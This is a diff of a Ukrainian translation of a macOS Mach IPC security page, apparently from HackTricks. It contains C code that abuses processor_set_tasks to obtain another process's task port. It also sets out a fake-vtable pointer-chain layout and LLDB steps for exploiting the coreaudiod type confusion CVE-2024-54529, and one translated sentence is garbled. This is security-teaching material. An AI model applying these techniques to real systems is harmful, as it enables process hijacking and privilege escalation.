+- `processor_set_tasks`: повертає масив прав надсилання для всіх task у наборі процесорів
+- `processor_set_threads`: повертає масив прав надсилання для всіх потоків у наборі процесорів
 - `processor_set_stack_usage`
 - `processor_set_info`
 
-Як зазначено в [**цій публікації**](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/), у минулому це давало змогу обійти згаданий вище захист, отримати порти завдань в інших процесах і керувати ними, викликаючи **`processor_set_tasks`** та отримуючи порт хоста для кожного процесу.<sup>[[10]](#references)</sup>\
-Сьогодні для використання цієї функції потрібні права root, і вона захищена, тому отримати ці порти можна лише для незахищених процесів.<sup>[[10]](#references)</sup>
+Як зазначено в [**цьому дописі**](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/), раніше це давало змогу обійти згаданий вище захист, отримати порти task інших процесів і керувати ними: для цього викликали **`processor_set_tasks`** та отримували порт host для кожного процесу.<sup>[[10]](#references)</sup>\
+Нині для використання цієї функції потрібні права root. Крім того, діє захист, тому отримати ці порти можна лише для незахищених процесів.<sup>[[10]](#references)</sup>
 
-Ви можете перевірити це за допомогою:
+Ви можете спробувати це за допомогою такого коду:
 
 <details>
 
-<summary><strong>код processor_set_tasks</strong></summary>
+<summary><strong>Код processor_set_tasks</strong></summary>
+
 ````c
 // Main part of the code from https://newosxbook.com/articles/PST2.html
 //gcc ./port_pid.c -o port_pid
@@ -1147,118 +1184,117 @@ API процесорів дають змогу керувати одним ло�
 mach_port_t task_for_pid_workaround(int Pid)
 {
 
-host_t        myhost = mach_host_self(); // host self is host priv if you're root anyway..
-mach_port_t   psDefault;
-mach_port_t   psDefault_control;
+  host_t        myhost = mach_host_self(); // host self is host priv if you're root anyway..
+  mach_port_t   psDefault;
+  mach_port_t   psDefault_control;
 
-task_array_t  tasks;
-mach_msg_type_number_t numTasks;
-int i;
+  task_array_t  tasks;
+  mach_msg_type_number_t numTasks;
+  int i;
 
-thread_array_t       threads;
-thread_info_data_t   tInfo;
+   thread_array_t       threads;
+   thread_info_data_t   tInfo;
 
-kern_return_t kr;
+  kern_return_t kr;
 
-kr = processor_set_default(myhost, &psDefault);
+  kr = processor_set_default(myhost, &psDefault);
 
-kr = host_processor_set_priv(myhost, psDefault, &psDefault_control);
-if (kr != KERN_SUCCESS) { fprintf(stderr, "host_processor_set_priv failed with error %x\n", kr);
-mach_error("host_processor_set_priv",kr); exit(1);}
+  kr = host_processor_set_priv(myhost, psDefault, &psDefault_control);
+ if (kr != KERN_SUCCESS) { fprintf(stderr, "host_processor_set_priv failed with error %x\n", kr);
+         mach_error("host_processor_set_priv",kr); exit(1);}
 
-printf("So far so good\n");
+  printf("So far so good\n");
 
-kr = processor_set_tasks(psDefault_control, &tasks, &numTasks);
-if (kr != KERN_SUCCESS) { fprintf(stderr,"processor_set_tasks failed with error %x\n",kr); exit(1); }
+  kr = processor_set_tasks(psDefault_control, &tasks, &numTasks);
+  if (kr != KERN_SUCCESS) { fprintf(stderr,"processor_set_tasks failed with error %x\n",kr); exit(1); }
 
-for (i = 0; i < numTasks; i++)
-{
-int pid;
-pid_for_task(tasks[i], &pid);
-printf("TASK %d PID :%d\n", i,pid);
-char pathbuf[PROC_PIDPATHINFO_MAXSIZE];
-if (proc_pidpath(pid, pathbuf, sizeof(pathbuf)) > 0) {
-printf("Command line: %s\n", pathbuf);
-} else {
-printf("proc_pidpath failed: %s\n", strerror(errno));
-}
-if (pid == Pid){
-printf("Found\n");
-return (tasks[i]);
-}
-}
+  for (i = 0; i < numTasks; i++)
+        {
+                int pid;
+                pid_for_task(tasks[i], &pid);
+                printf("TASK %d PID :%d\n", i,pid);
+				char pathbuf[PROC_PIDPATHINFO_MAXSIZE];
+				if (proc_pidpath(pid, pathbuf, sizeof(pathbuf)) > 0) {
+					printf("Command line: %s\n", pathbuf);
+				} else {
+					printf("proc_pidpath failed: %s\n", strerror(errno));
+				}
+            if (pid == Pid){
+                printf("Found\n");
+                return (tasks[i]);
+            }
+        }
 
-return (MACH_PORT_NULL);
+   return (MACH_PORT_NULL);
 } // end workaround
 
 
 
 int main(int argc, char *argv[]) {
-/*if (argc != 2) {
-fprintf(stderr, "Usage: %s <PID>\n", argv[0]);
-return 1;
-}
+    /*if (argc != 2) {
+        fprintf(stderr, "Usage: %s <PID>\n", argv[0]);
+        return 1;
+    }
 
-pid_t pid = atoi(argv[1]);
-if (pid <= 0) {
-fprintf(stderr, "Invalid PID. Please enter a numeric value greater than 0.\n");
-return 1;
-}*/
+    pid_t pid = atoi(argv[1]);
+    if (pid <= 0) {
+        fprintf(stderr, "Invalid PID. Please enter a numeric value greater than 0.\n");
+        return 1;
+    }*/
 
-int pid = 1;
+    int pid = 1;
 
-task_for_pid_workaround(pid);
-return 0;
+    task_for_pid_workaround(pid);
+    return 0;
 }
 
 ```
-
 ````
 
 </details>
 
 ## XPC
 
-### <span class="translation-source-anchor" id="basic-information"></span>Основні відомості
+### <span class="translation-source-anchor" id="basic-information-1"></span>Основна інформація
 
-XPC, which stands for XNU (the kernel used by macOS) inter-Process Communication, is a framework for **communication between processes** on macOS and iOS. XPC provides a mechanism for making **safe, asynchronous method calls between different processes** on the system. It's a part of Apple's security paradigm, allowing for the **creation of privilege-separated applications** where each **component** runs with **only the permissions it needs** to do its job, thereby limiting the potential damage from a compromised process.
+XPC, що означає inter-Process Communication (міжпроцесну комунікацію) для XNU (ядра, яке використовує macOS), — це фреймворк для **взаємодії між процесами** в macOS та iOS. XPC надає механізм для **безпечних асинхронних викликів методів між різними процесами** в системі. Він є частиною підходу Apple до безпеки й дає змогу **створювати застосунки з розділеними привілеями**, у яких кожен **компонент** працює, маючи **лише необхідні йому дозволи** для виконання свого завдання, що обмежує потенційну шкоду в разі компрометації процесу.
 
-For more information about how this **communication work** on how it **could be vulnerable** check:
+Докладніше про те, **як працює ця взаємодія** і **які в ній можуть бути вразливості**, дивіться тут:
 
 
 {{#ref}}
 macos-xpc/
 {{#endref}}
 
-## MIG - Mach Interface Generator
+## <span class="translation-source-anchor" id="mig---mach-interface-generator"></span>MIG - генератор інтерфейсів Mach
 
-MIG was created to **simplify the process of Mach IPC** code creation. This is because a lot of work to program RPC involves the same actions (packing arguments, sending the msg, unpacking the data in the server...).
+MIG було створено, щоб **спростити процес написання коду для Mach IPC**. Це пов’язано з тим, що програмування RPC потребує багато повторюваних дій (пакування аргументів, надсилання повідомлення, розпакування даних на сервері...).
 
-MIC basically **generates the needed code** for server and client to communicate with a given definition (in IDL -Interface Definition language-). Even if the generated code is ugly, a developer will just need to import it and his code will be much simpler than before.
+MIC фактично **генерує необхідний код** для взаємодії сервера й клієнта на основі заданого опису (мовою IDL — мовою визначення інтерфейсів). Навіть якщо згенерований код незграбний, розробнику достатньо буде імпортувати його, і власний код стане значно простішим, ніж раніше.
 
-For more info check:
+Докладніше дивіться:
 
 
 {{#ref}}
 macos-mig-mach-interface-generator.md
 {{#endref}}
 
-## MIG handler type confusion -> fake vtable pointer-chain hijack
+## <span class="translation-source-anchor" id="mig-handler-type-confusion---fake-vtable-pointer-chain-hijack"></span>Плутанина типів у MIG-обробнику -> перехоплення ланцюжка вказівників через підроблену vtable
 
-If a MIG handler **retrieves a C++ object by Mach message-supplied ID** (e.g., from an internal Object Map) and then **assumes a specific concrete type without validating the real dynamic type**, later virtual calls can dispatch through attacker-controlled pointers. In `coreaudiod`’s `com.apple.audio.audiohald` service (CVE-2024-54529), `_XIOContext_Fetch_Workgroup_Port` used the looked-up `HALS_Object` as an `ioct` and executed a vtable call via:<sup>[[9]](#references)</sup>
+Якщо MIG-обробник **отримує C++-об’єкт за ID, переданим у Mach-повідомленні** (наприклад, із внутрішньої Object Map), а потім **припускає конкретний тип, не перевіряючи фактичний динамічний тип**, подальші віртуальні виклики можуть виконуватися через вказівники, контрольовані атакувальником. У `coreaudiod`належності `com.apple.audio.audiohald` служба (CVE-2024-54529), `_XIOContext_Fetch_Workgroup_Port` використав знайдений `HALS_Object` як `ioct` і виконав виклик через vtable за допомогою:<sup>[[9]](#references)</sup>
 
 ```asm
 mov rax, qword ptr [rdi]
 call qword ptr [rax + 0x168]  ; indirect call through vtable slot
 ```
 
-Because `rax` comes from **multiple dereferences**, exploitation needs a structured pointer chain rather than a single overwrite. One working layout:
+Оскільки `rax` утворюється внаслідок **кількох розіменувань**, для експлуатації потрібен структурований ланцюжок вказівників, а не один перезапис. Один із працездатних варіантів розміщення:
 
-1. In the **confused heap object** (treated as `ioct`), place a **pointer at +0x68** to attacker-controlled memory.
-2. At that controlled memory, place a **pointer at +0x0** to a **fake vtable**.
-3. In the fake vtable, write the **call target at +0x168**, so the handler jumps to attacker-chosen code when dereferencing `[rax+0x168]`.
+1. У **heap-об’єкті, тип якого було переплутано** (який обробляється як `ioct`) розмістіть **вказівник за зміщенням +0x68** на пам’ять, контрольовану атакувальником.
+2. У цій контрольованій пам’яті розмістіть **вказівник за зміщенням +0x0** на **підроблену vtable**.
+3. У підробленій vtable запишіть **адресу виклику за зміщенням +0x168**, щоб під час розіменування `[rax+0x168]` обробник перейшов до коду, вибраного атакувальником.
 
-Conceptually:
+Схематично:
 
 ```
 HALS_Object + 0x68  -> controlled_object
@@ -1266,25 +1302,25 @@ HALS_Object + 0x68  -> controlled_object
 *(fake_vtable + 0x168)     -> RIP target
 ```
 
-### LLDB triage to anchor the gadget
+### <span class="translation-source-anchor" id="lldb-triage-to-anchor-the-gadget"></span>Аналіз у LLDB для визначення розташування гаджета
 
-1. **Break on the faulting handler** (or `mach_msg`/`dispatch_mig_server`) and trigger the crash to confirm the dispatch chain (`HALB_MIGServer_server -> dispatch_mig_server -> _XIOContext_Fetch_Workgroup_Port`).
-2. In the crash frame, disassemble to capture the **indirect call slot offset** (`call qword ptr [rax + 0x168]`).
-3. Inspect registers/memory to verify where `rdi` (base object) and `rax` (vtable pointer) originate and whether the offsets above are reachable with controlled data.
-4. Use the offset map to heap-shape the **0x68 -> 0x0 -> 0x168** chain and convert the type confusion into a reliable control-flow hijack inside the Mach service.
+1. **Установіть точку зупину на обробнику, у якому виникає збій** (або `mach_msg`/`dispatch_mig_server`) і спровокуйте збій, щоб підтвердити ланцюжок викликів (`HALB_MIGServer_server -> dispatch_mig_server -> _XIOContext_Fetch_Workgroup_Port`).
+2. У кадрі збою виконайте дизасемблювання, щоб визначити **зміщення слота непрямого виклику** (`call qword ptr [rax + 0x168]`).
+3. Перевірте регістри й пам’ять, щоб з’ясувати, звідки походять `rdi` (базовий об’єкт) і `rax` (вказівник на vtable), а також чи можна досягти наведених вище зміщень за допомогою контрольованих даних.
+4. Використайте карту зміщень, щоб сформувати в купі ланцюжок **0x68 -> 0x0 -> 0x168** і перетворити плутанину типів на надійне перехоплення потоку керування всередині служби Mach.
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Mach Ports – Darling Docs](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)
-- [2] [Code injection on macOS – knight.sc](https://knight.sc/malware/2019/03/15/code-injection-on-macos.html)
-- [3] [knightsc/inject.c – dlopen dylib injection into a remote Mach task (Gist)](https://gist.github.com/knightsc/45edfc4903a9d2fa9f5905f60b02ce5a)
-- [4] [Don't talk all at once: Elevating privileges on macOS by audit token spoofing – Sector 7](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)
-- [5] [XNU — `osfmk/mach/message.h` (Mach message structures and flags)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/message.h)
-- [6] [XNU — `osfmk/mach/mach_port.defs` (port manipulation MIG interface)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/mach_port.defs)
-- [7] [XNU — `osfmk/mach/task.defs` (`task_for_pid`, thread/task port operations)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/task.defs)
-- [8] [task_get_special_port – MIT Darwin XNU manual](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html)
-- [9] [Project Zero – Sound Barrier 2](https://projectzero.google/2026/01/sound-barrier-2.html)
-- [10] [About the processor_set_tasks() access to kernel memory vulnerability – reverse.put.as](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/)
-- [11] [XNU — `osfmk/ipc/ipc_port.h` (port rights and internals)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/ipc/ipc_port.h)
+- [1] [Порти Mach – документація Darling](https://docs.darlinghq.org/internals/macos-specifics/mach-ports.html)
+- [2] [Ін’єкція коду в macOS – knight.sc](https://knight.sc/malware/2019/03/15/code-injection-on-macos.html)
+- [3] [knightsc/inject.c – ін’єкція dylib через dlopen у віддалене завдання Mach (Gist)](https://gist.github.com/knightsc/45edfc4903a9d2fa9f5905f60b02ce5a)
+- [4] [Не говоріть усі одночасно: підвищення привілеїв у macOS шляхом підміни токена аудиту – Sector 7](https://sector7.computest.nl/post/2023-10-xpc-audit-token-spoofing/)
+- [5] [XNU — `osfmk/mach/message.h` (структури та прапорці повідомлень Mach)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/message.h)
+- [6] [XNU — `osfmk/mach/mach_port.defs` (інтерфейс MIG для маніпулювання портами)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/mach_port.defs)
+- [7] [XNU — `osfmk/mach/task.defs` (`task_for_pid`, операції з портами потоків і завдань)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/mach/task.defs)
+- [8] [task_get_special_port – посібник MIT Darwin XNU](https://web.mit.edu/darwin/src/modules/xnu/osfmk/man/task_get_special_port.html)
+- [9] [Project Zero – Звуковий бар’єр 2](https://projectzero.google/2026/01/sound-barrier-2.html)
+- [10] [Про вразливість доступу до пам’яті ядра через processor_set_tasks() – reverse.put.as](https://reverse.put.as/2014/05/05/about-the-processor_set_tasks-access-to-kernel-memory-vulnerability/)
+- [11] [XNU — `osfmk/ipc/ipc_port.h` (права доступу до портів і їхня внутрішня будова)](https://github.com/apple-oss-distributions/xnu/blob/main/osfmk/ipc/ipc_port.h)
 
 {{#include ../../../../banners/hacktricks-training.md}}
